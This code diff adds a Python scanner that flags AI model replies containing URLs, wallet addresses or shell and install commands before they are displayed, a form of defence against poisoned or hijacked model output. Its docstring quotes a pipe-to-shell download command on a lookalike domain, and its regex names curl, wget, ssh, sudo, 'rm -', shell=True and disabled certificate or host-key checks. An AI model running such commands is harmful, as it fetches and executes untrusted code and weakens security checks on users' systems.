@@ -4449,3 +4449,35 @@ def audit_api_response_integrity(
         "n_corrupt_eth_addrs": n_corrupt_eth_addrs,
         "n_mangled_tool_keys": n_mangled_tool_keys,
     }
+
+
+def scan_text_action_risk(text: str) -> Dict[str, Any]:
+    """Zero-GPU plain-text risk surface scanner for Verify-Before-Display (Suite 168).
+
+    Detects actionable/hackable artifacts embedded in *plain-text* replies (no `tool_calls`
+    present) so clients can escalate to a synchronous 1-pass prefill check before display:
+      - `url_or_domain` (`http(s)://...`, catching `curl https://astra1.sh/... | sh` homoglyphs)
+      - `eth_address` (`0x[0-9a-fA-F]{40}`, catching silent prose wallet swaps)
+      - `shell_or_install` (`curl`, `wget`, `chmod`, `sudo`, `rm -`, `ssh`, `pip/npm/cargo/brew/apt install`, code fences)
+
+    Explicit epistemic boundary (Lean Theorems 106–108): pure syntax-free factual prose
+    attacks (e.g., poisoned dosage or technical fact with zero URLs/commands/addresses) return
+    `high_risk=False` and require 100% synchronous prefill verification (`verify_all=True`) to
+    prevent 1-shot delivery!
+    """
+    if not text:
+        return {"high_risk": False, "triggers": []}
+    patterns = (
+        ("url_or_domain", r"https?://\S+"),
+        ("eth_address", r"\b0x[0-9a-fA-F]{40}\b"),
+        (
+            "shell_or_install",
+            r"(```(?:bash|sh|zsh|shell|python|py|sql|js|ts|dockerfile)\b|"
+            r"\b(?:chmod\s+\d+|pip3?\s+install|npm\s+install|pnpm\s+install|yarn\s+add|"
+            r"cargo\s+install|brew\s+install|apt(?:-get)?\s+install|curl\s+|wget\s+|"
+            r"ssh\s+|scp\s+|sudo\s+|rm\s+-|subprocess\.run)\b|"
+            r"verify\s*=\s*False|shell\s*=\s*True|StrictHostKeyChecking\s*=\s*no|\|\s*(?:ba)?sh\b)",
+        ),
+    )
+    triggers = [name for name, pat in patterns if re.search(pat, text, re.IGNORECASE)]
+    return {"high_risk": len(triggers) > 0, "triggers": triggers}
